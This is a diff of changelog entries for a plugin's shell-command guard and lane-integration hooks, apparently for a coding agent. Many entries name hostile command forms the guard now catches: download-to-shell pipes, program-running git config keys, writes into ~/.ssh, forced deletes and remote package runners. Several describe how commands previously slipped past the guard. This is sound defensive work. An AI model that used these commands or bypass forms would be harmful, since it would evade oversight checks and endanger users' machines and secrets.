+<li><code>scripts/run-scrubbed.sh</code> runs the command in a process group of its own and kills the whole group at the time
+limit (still exit 142), so a hung test's background children no longer survive it.</li>
+<li><code>evals/README.md</code> states the release subset's saved cost against the full suite of 846 sessions, not 834.</li>
+<li>Docs caught up with this release's changes: the README's hook table names patterns' vault notes at an edit, the
+functional spec the guard's <code>auth-path</code> rule and pipefail notice, skill-usage <code>--outcomes</code> and setup-check's
+core-rules question, the agents reference the implementer's and scout's new rules, and the parallel-lanes and
+implement-backlog pages the lane hooks, the vault-notes line and the <code>exit=</code> quote.</li>
+<li>The audit workflow splits a scope of <code>.</code> into one reviewer per group and top-level directory (plus the root files),
+and reports a perspective whose reviewer left a whole directory unread in <code>notCovered</code> as <code>partial: &lt;dirs&gt; not read</code>.</li>
+<li>security-auditor, database-reviewer and performance-engineer have the <code>Skill</code> tool, so the conventions skills the
+audit workflow's brief tells every reviewer to load can load.</li>
+<li>The audit workflow's Check screen refuses an unquoted <code>&lt;</code> and <code>(</code> (here-strings, process substitution) and a
+<code>sh</code>, <code>node</code> or <code>python3</code> operand outside the repository, and its Check brief has the scout confirm a script is
+tracked and read it before running it (D-record of audit.js amended 2026-12-11).</li>
+<li>brain-garden reads <code>[[folder/note\|alias]]</code>, the alias pipe Obsidian escapes inside a Markdown table, as a link to
+<code>note</code> (likewise an escaped <code>\#</code> heading mark or <code>\]</code>), so a table of links no longer reports a broken link and
+orphans every linked note. The secret pattern
+matches <code>sk-</code> and <code>[sr]k_(live|test)_</code> only at the start of the text or after a non-alphanumeric character, so note
+names such as <code>verify-task-premises-against-commits</code> are no longer reported as secrets (#221).</li>
+<li>implement-backlog triage counts a bare test id (<code>pytest tests/x.py::test_new</code> exiting 4 with &quot;not found&quot;) as red,
+not a broken <code>Check</code>, when its test file exists or the item creates it and only the named test is missing; the
+audit workflow's reviewer brief now asks for the guarded <code>test -f … &amp;&amp; grep -q … &amp;&amp; &lt;test&gt;</code> form, as
+audit-to-backlog does (#216).</li>
+<li>Hooks: repeat-failure no longer counts a progressing <code>git cherry-pick|rebase|revert|merge|am --continue</code> (or
+<code>--skip</code>) sequence as one repeated failure: for those steps the error joins the key, so a run that stops on the next
+commit's conflict starts its own count (#204).</li>
 <li>Hooks: a <code>patterns.py</code> crash is logged to <code>errors.jsonl</code> like the other hooks' crashes, so setup-check's
 <code>hook errors</code> line counts it; before, it left only the <code>DEVELOPER_OS_HOOK_TRACE</code> traceback.</li>
+<li>Docs: statements that contradicted their sources, among them the status of an approved capture, the vault lookup
+order, the conventions skills' <code>paths:</code> globs, the engineering skill count, the tests audit perspective and the CI branches.</li>
+<li>Guard: asks for <code>pnpm dlx</code>, <code>yarn dlx</code>, <code>pnpx</code>, <code>bunx</code>/<code>bun x</code>, <code>npm exec</code> and <code>uvx</code>/<code>pipx run</code> of a package the
+project lacks; for <code>find -exec rm</code>, <code>find | xargs rm</code> and <code>git clean</code> forced through <code>clean.requireForce</code>; through
+zsh precommand words (<code>noglob</code>, <code>nocorrect</code>, <code>coproc</code> and the like) and <code>=cmd</code>; for <code>gh api</code> writes to contents,
+branch protection, rulesets, collaborators and keys; and for writes to protected paths by <code>curl -o</code>, <code>wget -O</code>,
+<code>tar -C</code>, <code>unzip -d</code>, <code>rsync</code>, <code>cp -t</code> and <code>npm config set</code>. The secret pattern matches compound key names such as
+<code>AWS_SECRET_ACCESS_KEY=</code> and <code>PRIVATE_KEY=</code>.</li>
+<li>Hooks: an approved (<code>status: active</code>) inbox note no longer counts as expiring, and brain-index lists it under the
+same-stack section in other projects (D24 amended); a hyphenated frontmatter key after a block list no longer
+leaks its items; inbox expiry and frontmatter parsing live once, in <code>plugin/hooks/_notes.py</code>; a
+<code>CLAUDE_CONFIG_DIR</code> inside the session repository is ignored; the guard reads linked worktrees from <code>.git</code>
+instead of spawning <code>git worktree list</code>, and hooks that never spawn no longer import <code>subprocess</code>.</li>
+<li>Skills: implement-backlog, session-retro and docs-sync protect the project's integration branch as well as the
+default one; plan-status and session-retro never take <code>.devos-state.md</code> for a plan; release-changelog finds the
+last release when its tag sits on <code>main</code>; cleanup fast-forwards the base before deleting; merge-when-green deletes
+a squash-merged branch it pinned; pr-cycle resumes its own merge; brain-compile refreshes a compiled note in place
+after a diff and an A/B/C question; brain-garden archives with brain-review's collision and secret checks;
+brain-import-memory reads <code>autoMemoryDirectory</code> from the user settings only and sets its own config path.</li>
+<li>Scripts: <code>moved_refs.py</code> reports a reference into a deleted file; setup-check reports a hung <code>--version</code> as a
+timeout; session-retro's harvest skips lines of other repositories before parsing them; the audit Workflow names
+an unknown perspective, screens Checks with a read-only allowlist and re-verifies a REFUTED answer from a
+shallow read.</li>
+<li>Check: the References stage reads <code>plugin/*.js</code> and <code>site/*.html</code>; <code>plugin/SURFACE.txt</code> lists the Workflow
+script; the Python 3.8 floor flags <code>X | Y</code> annotations and <code>zip(strict=)</code>; the hook contract flags
+<code>raise SystemExit(2)</code>; new Hooks matrix and budget-figure stages; every regex grader of a <code>release</code> case has
+grader samples; orphan grader class names are gone; a <code>required</code> CI job aggregates <code>check</code> and <code>hooks</code>, and a
+release waits for a green <code>required</code> run on its commit.</li>
+<li>Site: the <code>ok</code> green meets WCAG AA contrast; Copy and "Open full size" buttons have their own names and a 24px
+target; the loop play button no longer announces the opposite state.</li>
+<li>Guard: <code>git check-ignore</code> and <code>git worktree list</code> now run through the shared git helper (HOOKS-02), so a
+repository's <code>core.fsmonitor</code> program no longer runs inside the hook before the ask.</li>
+<li>Guard: a <code>git config</code> write, <code>-c</code>, <code>--config-env</code> or <code>GIT_CONFIG_*</code> setting of a key that makes git run a program
+(<code>core.fsmonitor</code>, <code>core.sshCommand</code>, <code>core.pager</code>, <code>core.editor</code>, <code>credential.helper</code>, a filter, an alias that
+starts with <code>!</code> ...) asks in every permission mode, rule <code>gitconfig-exec</code> (HOOKS-03); reads and other keys pass.</li>
+<li>Guard: an Edit, Write or Bash write of a submodule's <code>.git/modules/&lt;name&gt;/config</code>, <code>config.worktree</code> or <code>hooks/</code>
+(nested names too) asks as git hook config (HOOKS-04); <code>.git/modules/&lt;name&gt;/HEAD</code> still passes.</li>
+<li>Guard: the <code>SECRET</code> pattern's <code>sk-</code> needs no letter or digit before it, so a kebab-case slug ending in <code>sk-</code>
+(<code>task-</code>, <code>ask-</code>, <code>disk-</code>, <code>flask-</code>, <code>risk-</code>) no longer asks on a WebFetch or a vault note, nor fails brain-capture's
+scan (HOOKS-08).</li>
+<li>Guard: an archive, sync or download into a parent of protected home files asks (<code>tar -xf a.tar -C ~</code>,
+<code>unzip a.zip -d ~</code>, <code>rsync -a x/ ~/</code>, <code>cp -t ~ .bashrc</code>, <code>wget -P ~</code>, <code>curl --output-dir ~</code>); rsync's destination is
+the last operand that is no option value (<code>rsync -a keys/ ~/.ssh/ --exclude .git</code>), and an attached <code>tar -C&lt;dir&gt;</code>
+is read (GUARD-01).</li>
+<li>Guard: <code>find -exec</code> past a wrapper (<code>sudo rm</code>, <code>env X=1 rm</code>) or a shell (<code>sh -c "rm …"</code>), <code>find</code>/<code>git ls-files</code>
+piped to <code>parallel rm</code> or <code>xargs rm</code>, <code>rm -f $(find …)</code>, <code>git --config-env NAME=VAR &lt;sub&gt;</code> (space form) and an
+earlier <code>export GIT_CONFIG_KEY_&lt;n&gt;=clean.requireForce</code> now count for the destroy check (GUARD-02).</li>
+<li>Guard: package runners that fetch through options the guard did not know now ask (<code>npm --registry URL exec x</code>,
+<code>pnpm --reporter silent dlx x</code>, <code>uvx -w x</code>, <code>--with-requirements</code>, <code>--index</code>, <code>--find-links</code>, <code>npm create</code>/<code>init x</code>,
+<code>pnpm</code>/<code>yarn</code>/<code>bun create</code>, <code>uv tool run x</code>) (GUARD-03).</li>
+<li>Guard: GraphQL <code>createCommitOnBranch</code>, <code>updateBranchProtectionRule</code> and <code>deleteBranchProtectionRule</code>,
+<code>gh repo deploy-key add --allow-write</code> and a <code>gh api</code> write to <code>repos/o/r/hooks</code> ask; <code>SECRET_KEY_BASE=</code> counts as a
+secret in a vault write; an attached <code>cp -t&lt;dir&gt;</code> is read (GUARD-05).</li>
+<li>Guard: a quoted assignment holding a space or a separator (<code>X=&quot;a b&quot; git push --force origin feat</code>,
+<code>GIT_SSH_COMMAND=&quot;sh -c x&quot; git fetch</code>, <code>curl … | X=&quot;a b&quot; sh</code>) no longer hides the next command from every Bash rule;
+<code>X=&quot;a b&quot; git status</code> still passes (GUARD-06).</li>
+<li>Guard: <code>git config set --value x &lt;key&gt;</code>, <code>--url</code>, an <code>=</code> in a subsection (<code>diff.a=b.textconv</code>, also in
+<code>GIT_CONFIG_KEY_&lt;n&gt;</code> and <code>--config-env</code>), a <code>--rename-section</code> into or out of a section with program keys, and
+<code>git config -e</code> with <code>GIT_EDITOR</code>, <code>EDITOR</code> or <code>VISUAL</code> set now ask as config writes (GUARD-07).</li>
+<li>Guard: <code>init.templateDir</code>, <code>uploadpack.packObjectsHook</code>, <code>trailer.&lt;t&gt;.cmd</code>, <code>sendemail.toCmd</code> and its kin,
+<code>browser.&lt;b&gt;.cmd</code>/<code>man.&lt;m&gt;.cmd</code>, <code>protocol[.ext].allow=always</code>, <code>GIT_TEMPLATE_DIR</code> and <code>GIT_EXEC_PATH</code> count as
+program-running git config (GUARD-08).</li>
+<li>Guard: copies and extracts into the home directory through a trailing-slash or glob source (<code>cp -R payload/ ~</code>),
+old-style tar flags (<code>tar xfC a.tar ~</code>), <code>--dir</code>/<code>--cd</code>, <code>pushd ~</code>, and relative writes after <code>cd ~</code> (<code>cp</code>, <code>ditto</code>,
+<code>&gt;&gt;</code>, <code>curl -O</code>) ask; <code>cd - &amp;&amp; tar -xf a.tar</code> no longer asks (GUARD-09).</li>
+<li>Guard: an exported git variable carries to later segments (<code>export GIT_PAGER=x; git log</code>); <code>GIT_EDITOR</code> and
+<code>GIT_SEQUENCE_EDITOR</code> count; <code>uv -q tool run x</code> asks like <code>uv tool run x</code>; a download piped to <code>osascript</code>, <code>pwsh</code>,
+<code>yash</code> and other interpreters asks; <code>git --attr-source</code> and <code>rsync --config</code> take their value (GUARD-10).</li>
+<li>Guard: <code>git clone --conf=&lt;key&gt;=v</code> and <code>-qc &lt;key&gt;=v</code> count as <code>--config</code>; a program variable set by <code>printf -vNAME</code>,
+<code>${NAME:=v}</code> (the command after it keeps command position), <code>NAME+=v</code>, <code>for NAME in</code>, <code>local -x</code>, <code>declare -n</code>, a
+name held in another variable (<code>printf -v $N</code>, <code>export $V</code>) or, under allexport (<code>set -a</code>, <code>set -eo allexport</code>, zsh
+<code>setopt -a</code>, <code>setopt a_llexport</code>, <code>unsetopt noallexport</code>, <code>bash -a -c</code>), any spelling asks; <code>cd $OLDPWD/</code>, <code>cd -1</code>,
+<code>cd ~1</code>, <code>~+1</code>, <code>~-/</code>, <code>$dirstack[1]</code> and redirects to <code>~-/f</code> or <code>~1/f</code> read as unknown like <code>cd -</code>; a relative write
+after the <code>cd</code> candidate cap overflows asks; a written path over 1024 bytes asks <code>slow</code> before it is resolved
+(GUARD-11).</li>
+<li>parallel-lanes: the allow-rule screen refuses a runner followed by a shell or code flag (<code>pnpm exec sh</code>,
+<code>uv run python -c</code>), any <code>*</code> word in a rule, and the runners and wrappers <code>poetry run</code>, <code>pipenv run</code>, <code>bundle exec</code>,
+<code>mise x</code>, <code>nix develop</code>, <code>direnv exec</code>, <code>caffeinate</code>, <code>arch</code>, <code>stdbuf</code> and others; <code>Bash(pnpm test:*)</code> stays
+allowed (LANES-02).</li>
+<li>parallel-lanes: <code>lanes.py integrate</code> runs the main checkout's own pre-commit hook over each lane's diff in a scratch
+worktree and refuses a lane the hook rejects, or one that changes a known hook config file
+(<code>.pre-commit-config.yaml</code>, <code>lefthook.yml</code>, <code>.gitleaks.toml</code> ...), so a lane's commits get the project's pre-commit
+scan; other files the hook reads at the lane's tip are not screened (LANES-HOOKS-01).</li>
+<li>Guard, review of that batch: an assignment value with an escaped space or quote or a <code>${…}</code> expansion no longer hides
+the next command; <code>popd</code>, <code>cd -</code>, a <code>cd</code> that may have failed (<code>;</code>, <code>||</code>) and a <code>cd</code> inside a subshell keep the home
+directory a candidate; <code>hook.&lt;name&gt;.command</code> and <code>git init</code>/<code>git clone --template</code> count as program-running git
+config; <code>export NAME</code> after <code>NAME=v</code> and <code>set -a</code> carry a git variable; <code>EDITOR</code>/<code>VISUAL</code> before a git command that
+opens an editor asks; a download piped to an interpreter with options before stdin (<code>python3 -u</code>) asks; a program
+key with a subsection over 200 characters still asks.</li>
+<li>parallel-lanes, review of that batch: the allow-rule screen strips quotes and backslashes, sees the program past a
+runner's options, refuses <code>bun exec</code>, <code>nix run</code>, <code>npm exec -c</code> and more launchers (<code>cross-env</code>, <code>nodemon</code>, <code>ssh</code>,
+<code>source</code> ...); at integrate the base's pre-commit hook runs on every lane commit, not only the net diff, with
+<code>GIT_ATTR_SOURCE</code> at the base, and a lane is refused before the hook when it adds an executable file or a symlink,
+changes a path the hook's text names as a whole word, or changes a hook config (case-insensitive, renames included);
+a config-defined <code>hook.&lt;name&gt;.event</code> pre-commit hook is reported as not run; a timed-out hook's process group is
+killed.</li>
+<li>parallel-lanes, integrate hook screen: the names a lane may not change now include the files behind the hook (husky
+v9's <code>.husky/_/pre-commit</code> shim hid <code>scripts/secret-scan.sh</code>; the base's <code>.pre-commit-config.yaml</code> and
+<code>lefthook.yml</code> entries), <code>.npmrc</code>, <code>.yarnrc*</code>, <code>.yarn/</code>, <code>.pnpmfile.js</code>, <code>bunfig.toml</code> and <code>.secretlintignore</code> are
+hook config, and a lane adding a line with the gitleaks allow marker, <code>pragma: allowlist secret</code>, <code>ggignore</code>,
+<code>trufflehog:ignore</code> or <code>secretlint-disable</code> is refused before the hook runs; any file under a directory the hook's
+scripts glob (<code>sh hooks.d/*.sh</code>) is refused whatever its mode, and only hook-manager configs are read for names, so a
+committed <code>.yarn/plugins</code> bundle no longer names <code>README.md</code>. The hook now runs on the base's working tree with only
+the index holding the lane's commit (<code>read-tree</code>), so every script, config or module it resolves is the base's and
+<code>git diff --cached</code> shows the lane's changes; <code>.gitallowed</code>, <code>.semgrepignore</code> and <code>.bandit</code> are hook config,
+<code>nosemgrep</code> and <code>nosec</code> (whole words) are suppressions, and a lane is refused when the files behind the hook cannot
+be read in full (byte or file cap, or a cut file list). A directory counts as run only after <code>sh</code>, <code>.</code>, <code>source</code>,
+<code>for … in</code> or <code>run-parts</code>, so <code>eslint "src/**/*.ts"</code> in a hook no longer refuses every lane under <code>src/</code>; names
+match in any letter case; the scratch worktree starts at the base, never a lane commit; <code>nosem</code> and the
+<code>pragma:allowlist</code>/<code>whitelist</code> spellings are suppressions.</li>
+<li>Guard: a run of thousands of <code>2&gt;&amp;1</code> redirects after a <code>cd</code>, or of unclosed <code>${X:-</code> expansions, no longer runs the
+guard past its timeout (it took up to 95 s, and a timed-out guard asks nothing).</li>
+<li>Guard: five misses closed. A home-directory candidate survives a failed <code>cd</code> in an <code>&amp;&amp;</code> chain, a <code>cd</code> after <code>||</code> and
+the four-candidate cap, and <code>builtin cd</code>, <code>command cd</code> and <code>cd $OLDPWD</code> are read like <code>cd</code>; an exported program
+variable keeps every value assigned to it and counts as running a program when <code>printf -v</code>, <code>read</code>, <code>eval</code> and the
+like set it; <code>EDITOR=</code> before <code>git commit -e</code>, <code>tag -e</code>, <code>add -e</code> or <code>branch --edit-description</code> asks, and <code>-Smykey</code>
+is no <code>-m</code>, while <code>git commit -S -m x</code> (a bare <code>-S</code> takes no word) passes; <code>git clone -c core.fsmonitor=…</code> asks
+like <code>git -c</code>.</li>
+<li>CI's hooks job prints its logs at once on a cancel; the audit workflow names an over-cap directory once in
+<code>notCovered</code>; the Counts stage can no longer read stray loop output as a mismatch; the workflow page counts ten
+Python hook scripts (HYG-01).</li>
 </ul>
     <h2 id="040---2026-12-09">[0.4.0] - 2026-12-09</h2>
     <h3 id="040-added">Added</h3>
